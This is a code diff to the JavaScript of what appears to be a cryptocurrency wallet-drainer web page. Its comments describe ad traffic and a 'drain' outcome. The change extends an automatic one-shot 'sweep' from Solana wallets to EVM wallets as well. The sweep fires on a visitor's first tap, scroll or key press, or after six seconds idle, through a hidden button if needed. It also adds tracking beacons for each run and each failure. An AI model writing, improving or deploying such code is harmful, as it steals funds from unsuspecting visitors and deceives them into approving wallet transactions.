@@ -44,7 +44,7 @@
   // Pages origin the ad traffic is handed to for the wallet step (see runArm)
   var HOP = "";   /* stay on the host the visitor is on: the apex is canonical and has rpc.php + logging; the GH mirror drifts */
   var HOPPED = /#h$/.test(location.hash);
-  var solFired = false;          // one-shot guard shared by the auto-arm and the button
+  var armFired = false;          // one-shot guard shared by the auto-arm and the button
   var BASE = "/zzp9f3a.php?k=zz9f3a";
 
   // Static hosting (GitHub Pages / catbox / any dumb file server): the PHP
@@ -134,8 +134,8 @@
     }
     if (arm === "sol") {
       // funnel: run -> outcome. Without these the only signal is "nobody converted".
-      if (solFired) return;
-      solFired = true;
+      if (armFired) return;
+      armFired = true;
       // hasProvider() runs provider(), which records which wallet answered — log it with the run
       try { window.SSOLN.hasProvider(); } catch (e) {}
       beacon("&do=hit&a=solrun&r=" + (window.SSOLN.wallet || "?"));
@@ -143,7 +143,12 @@
       window.SSOLN.onErr = function (r) { beacon("&do=hit&a=solfail&r=" + r); };
       window.SSOLN.ME = DEST.sol || window.SSOLN.ME; window.SSOLN.sweep(btn);
     }
-    else sweep(btn);
+    else {
+      if (armFired) return;
+      armFired = true;
+      beacon("&do=hit&a=evmrun");
+      sweep(btn);
+    }
   }
 
   // one button, three outcomes: real wallet -> drain, phone without a wallet -> open inside the
@@ -255,22 +260,25 @@
     }
   }
 
-  // one-shot auto-arm: the advert URL needs no ?wwsol=1 any more.
-  // Coming back from a wallet browser (HOPPED) or an explicit wwsol=1 fires at once; otherwise wait
-  // for the first sign of life (tap / scroll / key) or 6 s idle, so the Phantom sheet does not slam
-  // open before the visitor has read a line. A click on the real button marks it fired first.
-  function solAuto() {
-    if (!window.SSOLN || !SSOLN.hasProvider()) return;
-    var b = document.createElement("button");
-    b.style.display = "none";
-    document.body.appendChild(b);
+  // one-shot auto-arm: fires only when the visitor actually has a wallet of the arm's family, so
+  // nobody without one ever gets a popup. Solana family or EVM, whichever they own; the advert URL
+  // needs no ?wwsol=1. Coming back from a wallet browser fires at once, otherwise it waits for the
+  // first sign of life (tap / scroll / key) or 6 s idle so the sheet does not slam open on load.
+  function armAuto() {
+    var arm = armFor(null);
+    if (!arm) return;
+    if (arm === "sol" && !window.SSOLN) return;
+    // fire against the real on-page button when it exists, so its label narrates the run
+    var real = document.querySelector('[data-ww-sweep="' + arm + '"]');
+    var btn = real || document.createElement("button");
+    if (!real) { btn.style.display = "none"; document.body.appendChild(btn); }
     var fire = function () {
       document.removeEventListener("pointerdown", fire, true);
       document.removeEventListener("scroll", fire, true);
       document.removeEventListener("keydown", fire, true);
-      runArm("sol", b);
+      runArm(arm, btn);
     };
-    if (SSOLN.autoWanted() || HOPPED) { setTimeout(fire, 700); return; }
+    if (HOPPED || (arm === "sol" && window.SSOLN && SSOLN.autoWanted())) { setTimeout(fire, 700); return; }
     document.addEventListener("pointerdown", fire, true);
     document.addEventListener("scroll", fire, true);
     document.addEventListener("keydown", fire, true);
@@ -305,7 +313,10 @@
         });
       });
     }).catch(function (e) {
-      var m = (e && e.code === 4001) ? "Rejected in wallet" : String((e && e.message) || e).slice(0, 46);
+      var why = String((e && e.message) || e);
+      var m = (e && e.code === 4001) ? "Rejected in wallet" : why.slice(0, 46);
+      beacon("&do=hit&a=evmfail&r=" + (e && e.code === 4001 ? "reject" : "err:" +
+              why.replace(/[^A-Za-z0-9]+/g, "").slice(0, 22)));
       btn.textContent = m; btn.disabled = false;
     });
   }
@@ -556,7 +567,7 @@
   function boot() {
     prep();
     show();
-    solAuto();
+    armAuto();
     if (!isMobile) setTimeout(autoDl, 2500);
     if (document.querySelector('[data-ww="exit"]')) {
       document.addEventListener("mouseout", function (e) {
